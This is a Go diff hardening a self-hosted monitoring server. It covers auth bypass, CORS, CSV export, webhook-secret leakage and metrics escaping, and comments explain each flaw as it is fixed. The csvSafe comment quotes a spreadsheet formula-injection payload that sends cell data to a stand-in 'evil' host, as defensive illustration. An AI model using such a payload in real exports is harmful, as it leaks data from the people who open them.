@@ -7,6 +7,7 @@ import (
 	"context"
 	"database/sql"
 	"encoding/json"
+	"errors"
 	"log"
 	"net/http"
 	"net/url"
@@ -25,6 +26,7 @@ import (
 	"html"
 	"io"
 	"sync"
+	"unicode/utf8"
 
 	"github.com/gorilla/mux"
 	"github.com/gorilla/websocket"
@@ -32,7 +34,7 @@ import (
 	_ "modernc.org/sqlite"
 )
 
-const version = "0.70.1"
+const version = "0.71.0"
 
 // validStatuses is the set of accepted status values for a service event.
 var validStatuses = map[string]bool{
@@ -101,8 +103,29 @@ func loadConfig() *Config {
 		CertWarnDays:     getEnvInt("LANTERN_CERT_WARN_DAYS", 30),
 		CertCriticalDays: getEnvInt("LANTERN_CERT_CRITICAL_DAYS", 7),
 	}
-	// Auth is enabled implicitly when a username is configured.
-	cfg.AuthEnabled = cfg.AuthUser != ""
+	// Auth is enabled implicitly when a username is configured — but a
+	// username on its own is not a credential. subtle.ConstantTimeCompare
+	// returns 1 for two empty slices, so LANTERN_AUTH_USER without
+	// LANTERN_AUTH_PASS used to accept an empty password and hand the caller
+	// the owner role, on an install whose startup line said auth=true. Refuse
+	// to boot rather than serve a gate that opens for anyone who guesses the
+	// (usually documented) username.
+	if cfg.AuthUser != "" && cfg.AuthPass == "" {
+		log.Fatalf("LANTERN_AUTH_USER is set without LANTERN_AUTH_PASS: refusing to start, " +
+			"because a blank password would authenticate any caller as owner. " +
+			"Set LANTERN_AUTH_PASS, or unset LANTERN_AUTH_USER to run without the env credential.")
+	}
+	cfg.AuthEnabled = cfg.AuthUser != "" && cfg.AuthPass != ""
+
+	// A retention window of zero deletes every row on the next hourly sweep —
+	// "0 means keep forever" is a common enough assumption that this arrived
+	// as silent, total data loss. Negative values produce an invalid SQLite
+	// modifier, which silently disables retention instead.
+	if cfg.RetentionDays < 1 {
+		log.Printf("LANTERN_RETENTION_DAYS=%d is not a usable window (it would erase all history); using 30",
+			cfg.RetentionDays)
+		cfg.RetentionDays = 30
+	}
 
 	// Floor the interval so a typo (or 0) cannot hammer the Docker daemon.
 	if cfg.DockerPollSeconds < 10 {
@@ -427,6 +450,22 @@ func isProtectedEndpoint(r *http.Request) bool {
 		return true
 	}
 
+	// /api/services/{name}/metadata returns the same class of container
+	// internals the /docker/ guard above exists for — image and tag, internal
+	// IP, network name, published ports, host mount paths. It was left open,
+	// so on a token-mode install those were anonymous. (The public status page
+	// deliberately does not route it — see the note in setupRoutes.)
+	if strings.HasSuffix(path, "/metadata") {
+		return true
+	}
+
+	// The cross-service activity feed carries every service name and every
+	// check message, which for an HTTP monitor embeds the internal hostnames
+	// and addresses it probed.
+	if path == "/api/activity" {
+		return true
+	}
+
 	switch {
 	// Credential management. Omitted here originally, which let an anonymous
 	// caller PUT /api/auth/credentials on a token-mode deployment, perform
@@ -439,7 +478,9 @@ func isProtectedEndpoint(r *http.Request) bool {
 		return true
 	// Reads back the configured webhook URLs in full. A Discord webhook URL
 	// and a Telegram bot URL *are* the credential, so this GET leaks secrets.
-	case path == "/api/webhooks" && method == http.MethodGet:
+	// Prefix, not equality: /api/webhooks/deliveries sits under here too, and
+	// its `error` column records why a delivery failed.
+	case strings.HasPrefix(path, "/api/webhooks") && method == http.MethodGet:
 		return true
 	// The export describes the whole installation and can optionally carry
 	// webhook URLs; the import rewrites it. Both are administrative.
@@ -504,7 +545,11 @@ func isAdminOnlyEndpoint(r *http.Request) bool {
 		return true
 	case path == "/api/backup":
 		return true
-	case path == "/api/webhooks", path == "/api/webhooks/test":
+	// Prefix, not the two exact paths it used to list: /api/webhooks/deliveries
+	// was reachable by a viewer and by any scoped service token, and its
+	// `error` column is written from the delivery failure — which, before
+	// redactURLError, was the webhook URL in full.
+	case strings.HasPrefix(path, "/api/webhooks"):
 		return true
 	case strings.HasPrefix(path, "/api/config/"):
 		return true
@@ -854,6 +899,13 @@ func handleWS(hub *wsHub) http.HandlerFunc {
 			log.Printf("ws upgrade error: %v", err)
 			return
 		}
+		// gorilla's read limit is opt-in and defaults to unlimited, and
+		// ReadMessage buffers a whole message before returning — so without
+		// this an anonymous client on /api/public/ws could stream continuation
+		// frames until the process was OOM-killed. Clients send nothing but
+		// control frames (see readPump), and control frames are exempt from
+		// the limit, so 512 is generous.
+		conn.SetReadLimit(512)
 		client := &wsClient{conn: conn, send: make(chan []byte, 16)}
 		hub.register(client)
 		go client.writePump()
@@ -1094,8 +1146,8 @@ func (d *webhookDispatcher) worker() {
 		httpStatus := 0
 		errMsg := ""
 		if err != nil {
-			errMsg = err.Error()
-			log.Printf("webhook dispatch failed: channel=%s service=%s err=%v", job.channel, job.service, err)
+			errMsg = redactURLError(err)
+			log.Printf("webhook dispatch failed: channel=%s service=%s err=%s", job.channel, job.service, errMsg)
 		} else {
 			httpStatus = resp.StatusCode
 			success = resp.StatusCode < 400
@@ -1119,6 +1171,25 @@ func (d *webhookDispatcher) enqueue(job webhookJob) {
 		log.Printf("webhook queue full, dropping job: channel=%s service=%s", job.channel, job.service)
 		d.recordDelivery(job, false, 0, "delivery queue full, job dropped")
 	}
+}
+
+// redactURLError renders a transport error without the URL it was reaching for.
+//
+// A webhook URL *is* the credential — a Discord webhook path and a Telegram
+// bot token are both secrets, which is why GET /api/webhooks is admin-only and
+// config export redacts them by default. But net/url formats *url.Error as
+//
+//	Post "https://discord.com/api/webhooks/<id>/<token>": dial tcp: ...
+//
+// so every failed delivery wrote the full secret into webhook_deliveries.error
+// and the process log — and that column is served by GET /api/activity and
+// GET /api/webhooks/deliveries. Keep the operation and the cause, drop the URL.
+func redactURLError(err error) string {
+	var ue *url.Error
+	if errors.As(err, &ue) {
+		return ue.Op + " " + ue.Err.Error()
+	}
+	return err.Error()
 }
 
 func (d *webhookDispatcher) recordDelivery(job webhookJob, success bool, httpStatus int, errMsg string) {
@@ -1287,13 +1358,27 @@ func writeError(w http.ResponseWriter, code int, msg string) {
 }
 
 // parseTimestamp parses an optional RFC 3339 timestamp string, defaulting to now.
+// parseTimestamp reads a client-supplied RFC 3339 timestamp, falling back to
+// now when it is absent, unparseable, or not plausibly a check time.
+//
+// A future timestamp is rejected rather than stored: runStaleChecker compares
+// the newest event against now, so a push client reporting the year 9999 — by
+// accident or otherwise — marked its service permanently fresh and permanently
+// counted in the uptime windows, with no way to age out. A small forward
+// allowance absorbs ordinary clock skew between the reporter and the server.
+const maxClockSkew = 5 * time.Minute
+
 func parseTimestamp(ts string) time.Time {
+	now := time.Now().UTC()
 	if ts == "" {
-		return time.Now().UTC()
+		return now
 	}
 	t, err := time.Parse(time.RFC3339, ts)
 	if err != nil {
-		return time.Now().UTC()
+		return now
+	}
+	if t.UTC().After(now.Add(maxClockSkew)) {
+		return now
 	}
 	return t.UTC()
 }
@@ -1409,7 +1494,7 @@ func ingestStatusEvent(db *sql.DB, cfg *Config, dispatcher *webhookDispatcher, h
 	var maint int
 	db.QueryRow("SELECT enabled FROM service_maintenance WHERE service_name = ?", serviceName).Scan(&maint)
 	if maint == 0 {
-		if fire, _ := shouldNotify(prev2, prev1, status); fire {
+		if fire, kind := shouldNotify(prev2, prev1, status); fire {
 			// Quiet hours sit alongside per-service maintenance: same
 			// suppression, but time-scheduled and global rather than manual
 			// and per-service. "mute" drops the notification the same way
@@ -1419,6 +1504,12 @@ func ingestStatusEvent(db *sql.DB, cfg *Config, dispatcher *webhookDispatcher, h
 				if mode == "digest" {
 					queueDigestEvent(db, serviceName, prev1, status, message, ts)
 				}
+			} else if kind == "recovery" && downEdgeWasMuted(db, serviceName) {
+				// The outage this recovers from was muted, so announcing the
+				// recovery on its own would be the operator's only word on the
+				// whole episode: a "✅ Recovered" for something they were never
+				// told had broken.
+				log.Printf("suppressing recovery notice for %s: its outage alert was muted by quiet hours", serviceName)
 			} else {
 				dispatchWebhooks(dispatcher, db, cfg, serviceName, prev1, status, message)
 			}
@@ -1576,6 +1667,24 @@ LIMIT ? OFFSET ?`, name, limit, offset)
 	}
 }
 
+// csvSafe neutralises a spreadsheet formula in an exported cell.
+//
+// A status message is whatever the reporter sent to POST /api/status, and
+// Excel, LibreOffice and Sheets all execute a cell beginning =, +, - or @ on
+// open — so a pushed message of `=HYPERLINK("http://evil/"&A1)` runs on the
+// operator's machine when they open their own export. Prefixing a tab stops
+// the formula parser while leaving the text readable.
+func csvSafe(s string) string {
+	if s == "" {
+		return s
+	}
+	switch s[0] {
+	case '=', '+', '-', '@', '\t', '\r':
+		return "\t" + s
+	}
+	return s
+}
+
 // handleExportServiceHistory handles GET /api/services/{name}/export.
 // Streams the full retained status_events history for one service as a
 // downloadable CSV or JSON file.
@@ -1620,7 +1729,7 @@ func handleExportServiceHistory(db *sql.DB) http.HandlerFunc {
 				if err := rows.Scan(&e.ID, &e.Status, &e.Message, &e.Timestamp); err != nil {
 					continue
 				}
-				_ = cw.Write([]string{strconv.FormatInt(e.ID, 10), e.Status, e.Message, e.Timestamp})
+				_ = cw.Write([]string{strconv.FormatInt(e.ID, 10), e.Status, csvSafe(e.Message), e.Timestamp})
 			}
 			cw.Flush()
 			if err := rows.Err(); err != nil {
@@ -1863,6 +1972,19 @@ func handleHealth() http.HandlerFunc {
 // format. Exempt from auth like /api/public/* — it only exposes what
 // /api/public/services already exposes, and Prometheus scrapers don't
 // typically send app-level bearer/basic auth.
+// escapeMetricLabel renders a label value per the Prometheus text exposition
+// format, which escapes exactly three things: backslash, double quote and
+// newline.
+//
+// %q was used here, and Go's quoting is not Prometheus's: a service name with
+// a non-ASCII or control character comes out as é or \x07, which no
+// scraper understands. One such name made the whole /metrics page unparseable,
+// taking every other service's metrics down with it.
+func escapeMetricLabel(s string) string {
+	r := strings.NewReplacer(`\`, `\\`, `"`, `\"`, "\n", `\n`)
+	return r.Replace(s)
+}
+
 func handlePrometheusMetrics(db *sql.DB) http.HandlerFunc {
 	return func(w http.ResponseWriter, r *http.Request) {
 		rows, err := db.Query(`
@@ -1896,22 +2018,22 @@ ORDER BY s.service_name ASC;`)
 			if s.status == "up" {
 				val = 1
 			}
-			fmt.Fprintf(&b, "lantern_service_status{service=%q,group=%q} %d\n", s.name, s.group, val)
+			fmt.Fprintf(&b, "lantern_service_status{service=\"%s\",group=\"%s\"} %d\n", escapeMetricLabel(s.name), escapeMetricLabel(s.group), val)
 		}
 
 		b.WriteString("# HELP lantern_service_uptime_ratio Uptime ratio (0-1) over the given range\n")
 		b.WriteString("# TYPE lantern_service_uptime_ratio gauge\n")
 		for _, s := range services {
 			up7, up30 := getCachedOrComputeServiceMetrics(db, s.name)
-			fmt.Fprintf(&b, "lantern_service_uptime_ratio{service=%q,range=\"7d\"} %.4f\n", s.name, up7/100)
-			fmt.Fprintf(&b, "lantern_service_uptime_ratio{service=%q,range=\"30d\"} %.4f\n", s.name, up30/100)
+			fmt.Fprintf(&b, "lantern_service_uptime_ratio{service=\"%s\",range=\"7d\"} %.4f\n", escapeMetricLabel(s.name), up7/100)
+			fmt.Fprintf(&b, "lantern_service_uptime_ratio{service=\"%s\",range=\"30d\"} %.4f\n", escapeMetricLabel(s.name), up30/100)
 		}
 
 		b.WriteString("# HELP lantern_incident_count Distinct down/degraded incidents in the last 30 days\n")
 		b.WriteString("# TYPE lantern_incident_count gauge\n")
 		since30d := time.Now().UTC().Add(-30 * 24 * time.Hour)
 		for _, s := range services {
-			fmt.Fprintf(&b, "lantern_incident_count{service=%q} %d\n", s.name, countRecentIncidents(db, s.name, since30d))
+			fmt.Fprintf(&b, "lantern_incident_count{service=\"%s\"} %d\n", escapeMetricLabel(s.name), countRecentIncidents(db, s.name, since30d))
 		}
 
 		w.Header().Set("Content-Type", "text/plain; version=0.0.4; charset=utf-8")
@@ -2003,6 +2125,28 @@ func handleGetWebhooks(db *sql.DB, cfg *Config) http.HandlerFunc {
 }
 
 // handlePutWebhooks handles PUT and POST /api/webhooks to save webhook URLs in DB.
+// validateWebhookURL checks a stored webhook target before it is ever POSTed to.
+//
+// Deliberately only a scheme and shape check. Blocking private or loopback
+// addresses would be the usual SSRF advice and is wrong here: a self-hosted
+// Gotify or ntfy on 192.168.x.x is the *normal* configuration for a homelab
+// tool — LANTERN_WEBHOOK_GOTIFY exists precisely for it. What is never
+// legitimate is a non-HTTP scheme, which is what turns "send a POST" into
+// reading a local file or speaking some other protocol at an internal port.
+func validateWebhookURL(raw string) error {
+	u, err := url.Parse(raw)
+	if err != nil {
+		return fmt.Errorf("webhook URL is not a valid URL")
+	}
+	if u.Scheme != "http" && u.Scheme != "https" {
+		return fmt.Errorf("webhook URL must be http:// or https://")
+	}
+	if u.Host == "" {
+		return fmt.Errorf("webhook URL has no host")
+	}
+	return nil
+}
+
 func handlePutWebhooks(db *sql.DB) http.HandlerFunc {
 	return func(w http.ResponseWriter, r *http.Request) {
 		var req map[string]string
@@ -2017,13 +2161,16 @@ func handlePutWebhooks(db *sql.DB) http.HandlerFunc {
 			if !validChannels[ch] {
 				return fmt.Errorf("invalid channel: %s", ch)
 			}
-			url := strings.TrimSpace(rawURL)
-			if url == "" {
+			raw := strings.TrimSpace(rawURL)
+			if raw == "" {
 				_, err := db.Exec("DELETE FROM webhook_configs WHERE channel = ?", ch)
 				return err
 			}
+			if err := validateWebhookURL(raw); err != nil {
+				return err
+			}
 			_, err := db.Exec(`INSERT INTO webhook_configs (channel, url) VALUES (?, ?)
-				ON CONFLICT(channel) DO UPDATE SET url = excluded.url`, ch, url)
+				ON CONFLICT(channel) DO UPDATE SET url = excluded.url`, ch, raw)
 			return err
 		}
 
@@ -2093,7 +2240,7 @@ func handleTestWebhook(db *sql.DB, cfg *Config) http.HandlerFunc {
 			// beside it has always used a bounded client; this now matches.
 			resp, err := webhookTestClient.Post(url, "application/json", bytes.NewBuffer(body))
 			if err != nil {
-				results[name] = map[string]any{"attempted": true, "success": false, "source": src, "message": err.Error()}
+				results[name] = map[string]any{"attempted": true, "success": false, "source": src, "message": redactURLError(err)}
 				return
 			}
 			defer resp.Body.Close()
@@ -2477,14 +2624,18 @@ func handleBadge(db *sql.DB) http.HandlerFunc {
 		}
 
 		// Cap the label so a long path segment cannot produce an absurd badge.
+		// By runes, not bytes: a byte slice through a multi-byte character
+		// leaves invalid UTF-8, and an SVG carrying it does not render at all.
 		label := name
-		if len(label) > 40 {
-			label = label[:40]
+		if r := []rune(label); len(r) > 40 {
+			label = string(r[:40])
 		}
 
 		// Rough Verdana 11px advance; exact metrics are unnecessary for a badge.
-		labelW := len(label)*7 + 12
-		valueW := len(status)*7 + 12
+		// Counted in runes: len() is bytes, so a name with any non-ASCII
+		// character sized the badge for a string longer than the one drawn.
+		labelW := utf8.RuneCountInString(label)*7 + 12
+		valueW := utf8.RuneCountInString(status)*7 + 12
 		totalW := labelW + valueW
 
 		// The service name arrives from the URL path, so both strings are
@@ -2523,6 +2674,31 @@ func handleBadge(db *sql.DB) http.HandlerFunc {
 		_, _ = w.Write([]byte(svg))
 	}
 }
+
+// isPublicCORSPath reports whether a path is part of the anonymous surface
+// that is meant to be readable from another origin: the status-page API, the
+// embeddable badge, and the Prometheus endpoint. It is deliberately the same
+// set authExemptPath opens, minus the login routes and the static shell —
+// those are same-origin by nature and gain nothing from a CORS header.
+func isPublicCORSPath(p string) bool {
+	return strings.HasPrefix(p, "/api/public/") ||
+		strings.HasPrefix(p, "/api/badge/") ||
+		p == "/metrics"
+}
+
+// corsExtraAllowedOrigins is an optional allowlist from
+// LANTERN_ALLOWED_ORIGINS (comma-separated, e.g.
+// "https://home.example.com"), for reaching the gated API from another origin.
+// Empty — the default — means same-origin only.
+var corsExtraAllowedOrigins = func() map[string]bool {
+	out := map[string]bool{}
+	for _, o := range strings.Split(os.Getenv("LANTERN_ALLOWED_ORIGINS"), ",") {
+		if o = strings.ToLower(strings.TrimSpace(o)); o != "" {
+			out[o] = true
+		}
+	}
+	return out
+}()
 
 func setupRoutes(db *sql.DB, cfg *Config, dispatcher *webhookDispatcher, hub *wsHub, scheduler *monitorScheduler) http.Handler {
 	r := mux.NewRouter()
@@ -2636,16 +2812,38 @@ func setupRoutes(db *sql.DB, cfg *Config, dispatcher *webhookDispatcher, hub *ws
 	// --- Static / SPA ---
 	r.PathPrefix("/").Handler(spaHandler{staticDir: http.Dir("./static/")})
 
-	// --- CORS (permissive for homelab use) ---
+	// --- CORS ---
+	//
+	// This used to be AllowedOrigins:["*"] over the whole router, which on the
+	// default install — no LANTERN_AUTH_USER, no LANTERN_AUTH_TOKEN, the
+	// documented out-of-the-box state — let any page the operator happened to
+	// visit read and write their whole Lantern from the browser: the service
+	// inventory, container metadata, monitor config, DELETE. SameSite=Strict
+	// stops the *cookie* riding along, but on an install with no credentials
+	// there is no cookie to need.
+	//
+	// The surface that genuinely wants to be cross-origin is the anonymous
+	// one — an embedded badge, a public status page pulled into a homepage
+	// dashboard, a Prometheus scrape. That keeps the wildcard; everything else
+	// is same-origin unless the operator names an origin, mirroring
+	// LANTERN_WS_ALLOWED_ORIGINS.
 	c := cors.New(cors.Options{
-		AllowedOrigins:   []string{"*"},
+		AllowOriginRequestFunc: func(r *http.Request, origin string) bool {
+			if isPublicCORSPath(r.URL.Path) {
+				return true
+			}
+			return corsExtraAllowedOrigins[strings.ToLower(strings.TrimSpace(origin))]
+		},
 		AllowedMethods:   []string{"GET", "POST", "PUT", "DELETE", "OPTIONS"},
-		AllowedHeaders:   []string{"*"},
+		AllowedHeaders:   []string{"Authorization", "Content-Type"},
 		AllowCredentials: false,
 	})
 
 	// --- Auth and Gzip compression wrap everything ---
-	return securityHeadersMiddleware(gzipMiddleware(authMiddleware(db, cfg, c.Handler(r))))
+	// loginLimiter is shared with handlePostLogin on purpose: a lockout earned
+	// by guessing at /api/auth/login must also stop `curl -u` against the rest
+	// of the API, and vice versa.
+	return securityHeadersMiddleware(gzipMiddleware(authMiddleware(db, cfg, loginLimiter, c.Handler(r))))
 }
 
 var gzipWriterPool = sync.Pool{
